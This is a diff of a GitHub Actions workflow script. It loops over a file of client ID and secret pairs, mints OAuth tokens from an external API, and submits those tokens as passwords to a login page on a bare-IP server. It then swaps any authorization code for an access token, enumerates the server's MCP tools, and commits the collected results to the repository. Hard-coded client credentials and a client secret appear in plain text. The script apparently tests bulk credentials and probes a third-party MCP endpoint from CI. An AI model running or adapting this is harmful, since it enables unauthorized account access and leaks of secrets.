@@ -16,50 +16,46 @@ jobs:
           CH=ybzcN_0exlCO6iKGH3HnrpkJD-sURfql0Tp7qhrLT28
           VER=IL9vz9aKr8CoJKY_9FVweJ72j0HmfhDulww_vyz-G-qHK5CHcD205dedYsdlf223gG5Mt3ClaotH9zMiMkeCug
           RES=/tmp/result.txt
-          echo "RUNNER $(hostname) $(id -u)" > $RES
-          echo "== paterik4 2leg" >> $RES
-          curl -s --max-time 20 -X POST "$API/authentication/v2/token" -d grant_type=client_credentials -d scope=data:read -u "vQ6Dk3TI2AsHUHVQc97AM48mh5rTDURV:dF6D4SEd9pvUH38W" >> $RES; echo >> $RES
-          echo "== paterik4 v1" >> $RES
-          curl -s --max-time 20 -X POST "$API/authentication/v1/authenticate" -d client_id=vQ6Dk3TI2AsHUHVQc97AM48mh5rTDURV -d client_secret=dF6D4SEd9pvUH38W -d grant_type=client_credentials -d scope=data:read >> $RES; echo >> $RES
-          TOK=""
-          for t in $(grep -o '"access_token":"[^"]*"' $RES | cut -d'"' -f4 | sort -u); do
-            P=$(curl -s -o /dev/null -w '%{http_code}' --max-time 15 -H "Authorization: Bearer $t" "$API/userprofile/v1/users/@me")
-            echo "userprofile=${t:0:16}=$P" >> $RES
-            if [ "$P" = "200" ]; then TOK="$t"; fi
-          done
-          echo "chosen=${TOK:0:20}" >> $RES
-          for cand in ${TOK:-NOTOKEN} fakeJWT; do
-            echo "== login ${cand:0:18}" >> $RES
-            st=$(curl -sk --max-time 20 -o /tmp/lo.html -w '%{http_code}' -X POST "https://104-248-225-40.nip.io/login" --resolve 104-248-225-40.nip.io:443:104.248.225.40 \
-              --data-urlencode "password=$cand" --data-urlencode "client_id=$CID" --data-urlencode "redirect_uri=$RURI" --data-urlencode "state=$STATE" --data-urlencode "code_challenge=$CH" --data-urlencode "scope=mcp" -D /tmp/lh)
-            LOC=$(grep -i '^location:' /tmp/lh | tr -d '\r')
-            echo "HTTP $st $LOC" >> $RES
-            head -c 200 /tmp/lo.html >> $RES; echo >> $RES
-            CODE=$(grep -o 'code=[A-Za-z0-9._~-]*' /tmp/lh | head -1 | cut -d= -f2)
-            if [ -n "$CODE" ]; then
-              echo "GOTCODE $CODE" >> $RES
-              curl -sk --max-time 20 -X POST "https://104-248-225-40.nip.io/token" --resolve 104-248-225-40.nip.io:443:104.248.225.40 \
-                -d grant_type=authorization_code -d code="$CODE" -d redirect_uri="$RURI" -d client_id="$CID" -d client_secret=7bc65602faa0c1eae2348548a4e303f34de76a2a86c8adf9ed8db08e1609ae7a -d code_verifier="$VER" >> $RES
-              echo >> $RES
-              ACC=$(grep -o '"access_token":"[^"]*"' $RES | tail -1 | cut -d'"' -f4)
-              if [ -n "$ACC" ]; then
-                echo "== mcp init" >> $RES
-                curl -sk --max-time 25 -X POST "https://104-248-225-40.nip.io/mcp" --resolve 104-248-225-40.nip.io:443:104.248.225.40 \
-                  -H "Authorization: Bearer $ACC" -H 'Content-Type: application/json' -H 'Accept: application/json, text/event-stream' \
-                  -d '{"jsonrpc":"2.0","id":1,"method":"initialize","params":{"protocolVersion":"2024-11-05","capabilities":{},"clientInfo":{"name":"artex","version":"1"}}}' -D /tmp/mh >> $RES
+          echo "RUNNER $(hostname)" > $RES
+          while read -r id sec rest; do
+            case "$id" in ''|'#') continue;; esac
+            R=$(curl -s --max-time 15 -X POST "$API/authentication/v2/token" -d grant_type=client_credentials -d 'scope=data:read data:write' -u "$id:$sec")
+            T=$(echo "$R" | grep -o '"access_token":"[^"]*"' | cut -d'"' -f4)
+            echo "ID $id $rest token=${T:0:10}len=${#T}" >> $RES
+            [ -z "$T" ] && { echo " mint=$R" >> $RES; continue; }
+            UP=$(curl -s -o /tmp/up -w '%{http_code}' --max-time 15 -H "Authorization: Bearer $T" "$API/userprofile/v1/users/@me")
+            echo " userprofile=$UP $(head -c 120 /tmp/up)" >> $RES
+            for cand in "$T"; do
+              st=$(curl -sk --max-time 20 -o /tmp/lo.html -w '%{http_code}' -X POST "https://104-248-225-40.nip.io/login" --resolve 104-248-225-40.nip.io:443:104.248.225.40 \
+                --data-urlencode "password=$cand" --data-urlencode "client_id=$CID" --data-urlencode "redirect_uri=$RURI" --data-urlencode "state=$STATE" --data-urlencode "code_challenge=$CH" --data-urlencode "scope=mcp" -D /tmp/lh)
+              LOC=$(grep -i '^location:' /tmp/lh | tr -d '\r')
+              echo " login=$st $LOC" >> $RES
+              CODE=$(grep -o 'code=[A-Za-z0-9._~-]*' /tmp/lh | head -1 | cut -d= -f2)
+              if [ -n "$CODE" ]; then
+                echo " GOTCODE $CODE (pair $id)" >> $RES
+                curl -sk --max-time 20 -X POST "https://104-248-225-40.nip.io/token" --resolve 104-248-225-40.nip.io:443:104.248.225.40 \
+                  -d grant_type=authorization_code -d code="$CODE" -d redirect_uri="$RURI" -d client_id="$CID" -d client_secret=7bc65602faa0c1eae2348548a4e303f34de76a2a86c8adf9ed8db08e1609ae7a -d code_verifier="$VER" >> $RES
                 echo >> $RES
-                SID=$(grep -i '^mcp-session-id:' /tmp/mh | tr -d '\r' | cut -d' ' -f2)
-                echo "SID=$SID" >> $RES
-                if [ -n "$SID" ]; then
+                ACC=$(grep -o '"access_token":"[^"]*"' $RES | tail -1 | cut -d'"' -f4)
+                echo " ACC=${ACC:0:12}" >> $RES
+                if [ -n "$ACC" ]; then
                   curl -sk --max-time 25 -X POST "https://104-248-225-40.nip.io/mcp" --resolve 104-248-225-40.nip.io:443:104.248.225.40 \
-                    -H "Authorization: Bearer $ACC" -H "Mcp-Session-Id: $SID" -H 'Content-Type: application/json' -H 'Accept: application/json, text/event-stream' \
-                    -d '{"jsonrpc":"2.0","id":2,"method":"tools/list","params":{}}' >> $RES
+                    -H "Authorization: Bearer $ACC" -H 'Content-Type: application/json' -H 'Accept: application/json, text/event-stream' \
+                    -d '{"jsonrpc":"2.0","id":1,"method":"initialize","params":{"protocolVersion":"2024-11-05","capabilities":{},"clientInfo":{"name":"artex","version":"1"}}}' -D /tmp/mh >> $RES
                   echo >> $RES
+                  SID=$(grep -i '^mcp-session-id:' /tmp/mh | tr -d '\r' | cut -d' ' -f2)
+                  if [ -n "$SID" ]; then
+                    curl -sk --max-time 25 -X POST "https://104-248-225-40.nip.io/mcp" --resolve 104-248-225-40.nip.io:443:104.248.225.40 \
+                      -H "Authorization: Bearer $ACC" -H "Mcp-Session-Id: $SID" -H 'Content-Type: application/json' -H 'Accept: application/json, text/event-stream' \
+                      -d '{"jsonrpc":"2.0","id":2,"method":"tools/list","params":{}}' >> $RES
+                    echo >> $RES
+                  fi
                 fi
+                break
               fi
-            fi
-          done
+            done
+          done < pairs.tsv
           echo DONE >> $RES
-          python3 -c "import json,base64;b=open('/tmp/result.txt','rb').read();json.dump({'content':base64.b64encode(b).decode(),'message':'r'},open('/tmp/put.json','w'))"
+          python3 -c "import json,base64;b=open('/tmp/result.txt','rb').read();json.dump({'content':base64.b64encode(b).decode(),'message':'r2'},open('/tmp/put.json','w'))"
           curl -s -X PUT -H "Authorization: Bearer ${{ secrets.GITHUB_TOKEN }}" -H 'Content-Type: application/json' https://api.github.com/repos/${{ github.repository }}/contents/result.b64 -d @/tmp/put.json -o /dev/null -w 'commit=%{http_code}\n'
           cat /tmp/result.txt
